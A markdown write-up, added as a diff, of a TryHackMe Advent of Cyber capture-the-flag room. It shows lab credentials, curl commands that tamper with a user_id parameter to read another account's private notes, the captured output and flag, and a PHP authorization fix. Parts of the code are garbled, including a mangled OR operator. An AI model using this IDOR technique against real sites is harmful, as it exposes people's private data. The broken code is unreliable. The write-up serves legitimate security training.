@@ -1,0 +1,157 @@
+Markdown
+# Advent of Cyber 2026 — Day 9: Next Door Neighbour
+
+- **Room:** Next Door Neighbour (`idor-aoc2026-n8fbmwsa5v`)
+- **Platform:** [TryHackMe](https://tryhackme.com/room/idor-aoc2026-n8fbmwsa5v)
+- **Vulnerability Class:** Insecure Direct Object Reference (IDOR) / Broken Object Level Authorization
+- **Target IP:** `10.112.133.250`
+- **AttackBox IP:** `10.112.184.3`
+- **Credentials Used:** `mcskidy` / `h0meAl0ne2026`
+- **Status:** Completed (9-day streak, Sapphire League)
+
+---
+
+## Executive Summary
+
+The Wareville Gazette Subscriber Portal (`http://10.112.133.250`) authenticates users via a session cookie (`PHPSESSID`) at `/index.php`, then loads subscriber profile details and **Private account notes** in `/account.php?user_id=<id>` without verifying whether the authenticated session belongs to the requested `user_id`.
+
+By signing in as `mcskidy` (`user_id=54`) and modifying the `user_id` query parameter to `1`, an authenticated user can access **Wendell Barlowe's** account (`Subscriber reference 1`, Head of Security) and retrieve the portal recovery flag:
+
+`THM{n3v3r_ch3ck3d_th3_t1ck3t}`
+
+---
+
+## Previews & Output Captures
+
+### Preview 1: Authenticated Baseline (`user_id=54` — McSkidy)
+
+```text
+The Wareville Gazette
+Subscriber Portal
+Sign out
+McSkidy
+Subscriber reference 54
+
+Subscription
+    Print and online
+Email
+    mcskidy@tbfc.thm
+Delivery address
+    14 Frostmill Road, Wareville
+Member since
+    November 2019
+
+Private account notes
+Delivery paused over the holidays. Subscriber asked to be contacted by email only.
+The Wareville Gazette, 4 Harbour Row, Wareville.
+Preview 2: Unauthenticated Probe (302 Redirect to /index.php)
+Plaintext
+root@ip-10-112-184-3:~# curl -i -s "[http://10.112.133.250/account.php?user_id=1](http://10.112.133.250/account.php?user_id=1)" | head -n 25
+HTTP/1.1 302 Found
+Date: Wed, 09 Dec 2026 20:43:36 GMT
+Server: Apache/2.4.58 (Ubuntu)
+Set-Cookie: PHPSESSID=38a2cpr5ug8fs4dimcqpdhp66v; path=/
+Expires: Thu, 19 Nov 1981 08:52:00 GMT
+Cache-Control: no-store, no-cache, must-revalidate
+Pragma: no-cache
+Location: /index.php
+Content-Length: 0
+Content-Type: text/html; charset=UTF-8
+Preview 3: Login Form Discovery on /index.php (/login.php Returned 404)
+Plaintext
+root@ip-10-112-184-3:~# curl -s -c /tmp/cookies.txt "[http://10.112.133.250/index.php](http://10.112.133.250/index.php)" | grep -iE "<form|<input|<button"
+<!DOCTYPE html><html lang="en-GB"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Sign in - Gazette Subscribers</title><link rel="stylesheet" href="/assets/style.css"></head><body><header class="bar"><div class="wrap"><div class="brand">The Wareville Gazette<small>Subscriber Portal</small></div></div></header><main><div class="wrap"><div class="card"><h1>Sign in</h1><h2>Manage your Gazette subscription</h2><form method="post" action="/index.php"><label for="username">Username</label><input type="text" id="username" name="username" autocomplete="off" autofocus><label for="password">Password</label><input type="password" id="password" name="password"><button type="submit">Sign in</button></form></div></div></main><footer><div class="wrap">The Wareville Gazette, 4 Harbour Row, Wareville.</div></footer></body></html>
+Preview 4: Authenticated IDOR Exploitation (user_id=1 — Wendell Barlowe)
+Plaintext
+root@ip-10-112-184-3:~# curl -s -b /tmp/cookies.txt "[http://10.112.133.250/account.php?user_id=1](http://10.112.133.250/account.php?user_id=1)" \
+  | grep -i -E "flag|note|security|wareville|thm\{" -C 4
+<!DOCTYPE html><html lang="en-GB"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Your account - Gazette Subscribers</title><link rel="stylesheet" href="/assets/style.css"></head><body><header class="bar"><div class="wrap"><div class="brand">The Wareville Gazette<small>Subscriber Portal</small></div><a href="/logout.php">Sign out</a></div></header><main><div class="wrap"><div class="card"><h1>Wendell Barlowe</h1><h2>Subscriber reference 1</h2><dl><dt>Subscription</dt><dd>Staff account, Head of Security</dd><dt>Email</dt><dd>wendell.barlowe@gazette.thm</dd><dt>Delivery address</dt><dd>2 Quay Cottages, Wareville</dd><dt>Member since</dt><dd>March 2004</dd></dl><div class="notes"><strong>Private account notes</strong>Reminder to self: the pattern is the same in every case. Every household that clicked had somebody named on our own staff page, and every one of those emails quoted something the Gazette had already published itself. Whoever is doing this read the town first and then wrote to it. I have put that to the council twice now and been told both times not to alarm anyone.
+
+Portal recovery key: THM{n3v3r_ch3ck3d_th3_t1ck3t}</div></div></div></main><footer><div class="wrap">The Wareville Gazette, 4 Harbour Row, Wareville.</div></footer></body></html>
+Step-by-Step Reproduction
+1. Confirm Session Enforcement on /account.php
+Bash
+curl -i -s "[http://10.112.133.250/account.php?user_id=1](http://10.112.133.250/account.php?user_id=1)" | head -n 25
+2. Inspect Login Form Fields on /index.php
+Bash
+curl -s -c /tmp/cookies.txt "[http://10.112.133.250/index.php](http://10.112.133.250/index.php)" | grep -iE "<form|<input|<button"
+3. Authenticate and Save Session Cookie Jar
+Bash
+curl -s -L -c /tmp/cookies.txt -b /tmp/cookies.txt \
+  -d "username=mcskidy&password=h0meAl0ne2026" \
+  "[http://10.112.133.250/index.php](http://10.112.133.250/index.php)" > /dev/null
+4. Access Target Object (user_id=1)
+Bash
+curl -s -b /tmp/cookies.txt "[http://10.112.133.250/account.php?user_id=1](http://10.112.133.250/account.php?user_id=1)" \
+  | grep -i -E "flag|note|security|wareville|thm\{" -C 4
+5. Clean Text Extraction (Optional)
+Bash
+curl -s -b /tmp/cookies.txt "[http://10.112.133.250/account.php?user_id=1](http://10.112.133.250/account.php?user_id=1)" \
+  | sed -e 's/<[^>]*>/ /g' -e 's/  */ /g' | grep -v '^[[:space:]]*$'
+Task Answers & Key Findings
+Direct Object Parameter: user_id
+
+Target Account Accessed: user_id=1 — Wendell Barlowe (wendell.barlowe@gazette.thm, 2 Quay Cottages, Wareville, Staff account, Head of Security, member since March 2004)
+
+Flag / Portal Recovery Key: THM{n3v3r_ch3ck3d_th3_t1ck3t}
+
+Task 3 (Hiding the Number Is Not a Fix): Completed by verifying understanding that encoding (Base64), obfuscation, or non-sequential/random IDs do not substitute for server-side authorization checks.
+
+Why Obscurity Is Not a Fix & Remediation
+Why Obscurity Fails
+Encoding is reversible: Base64 (54 -> NTQ=) or hex encoding only transforms data representation without access control.
+
+Identifiers leak: UUIDs or random tokens reduce brute-force guessing, but any leaked ID in URLs, logs, referrals, or notifications still allows unauthorized access if ownership is unchecked.
+
+Authentication != Authorization: Being logged in (PHPSESSID) proves identity, not permission to read another subscriber's private notes or address.
+
+Server-Side Remediation Pattern (PHP Example)
+PHP
+<?php
+session_start();
+
+if (!isset($_SESSION['authenticated_user_id'],$_SESSION['role'])) {
+    header('Location: /index.php');
+    exit;
+}
+
+$requestedUserId = filter_input(INPUT_GET, 'user_id', FILTER_VALIDATE_INT);
+if ($requestedUserId === false \vert{}\vert{}$requestedUserId === null) {
+    http_response_code(400);
+    exit('Invalid user_id');
+}
+
+$isOwner = ((int) $_SESSION['authenticated_user_id'] ===$requestedUserId);
+$isPrivileged = ($_SESSION['role'] === 'security_admin');
+
+if (!$isOwner && !$isPrivileged) {
+    http_response_code(403);
+    exit('Forbidden: You are not authorized to view this account.');
+}
+
+// Proceed with parameterized query using $requestedUserId
+Verification & Cleanup
+Remove local cookie artifacts from the AttackBox when finished:
+
+Bash
+rm -f /tmp/cookies.txt
+
+---
+
+### Quick Save Command for Your Repo (`cat << 'EOF'`)
+If you want to write this directly to a file inside your Advent of Cyber repository on Linux/AttackBox:
+
+```bash
+mkdir -p day09-next-door-neighbour
+cat << 'EOF' > day09-next-door-neighbour/README.md
+# Advent of Cyber 2026 — Day 9: Next Door Neighbour
+
+- **Room:** Next Door Neighbour (`idor-aoc2026-n8fbmwsa5v`)
+- **Target IP:** `10.112.133.250`
+- **AttackBox IP:** `10.112.184.3`
+- **Parameter:** `user_id`
+- **Flag:** `THM{n3v3r_ch3ck3d_th3_t1ck3t}`
+
+## Summary
+Authenticated as `mcskidy` (`h0meAl0ne2026`) against `/index.php` with session cookie persistence (`PHPSESSID`), then requested `/account.php?user_id=1` to view Wendell Barlowe's private account notes and recover the flag.
+EOF
